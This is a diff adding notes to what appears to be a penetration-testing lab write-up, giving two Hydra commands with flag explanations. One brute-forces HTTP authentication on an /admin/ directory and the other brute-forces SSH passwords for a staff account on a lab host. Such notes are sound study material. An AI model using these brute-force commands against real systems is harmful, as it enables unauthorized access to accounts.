@@ -40,5 +40,17 @@
 ## Password Cracking 
 
 ### Hydra 
+> Used to bypass authentication on the protected directory for 3 of the shire staff. As well as, brute-force the ssh passwords for 3 of the shire staff. 
 
-### Medusa? 
+1. To bypass authentication on the protected directory I used the following command: 
+    - ```hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/```
+        - ```-l```: specifies a username 
+        - ```-P```: specifies a wordlist of passwords 
+        - ```-s```: specifies the port number 
+        - ```-f```: exit when a login/pass pair is found
+
+2. Brute-force ssh connection use the following command: 
+    - ```hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh```
+        - ```-l```: specifies a username
+        - ```-P```: specifies a wordlist of passwords
+        - ```-t```: run tasks number of connects in parallel per target 
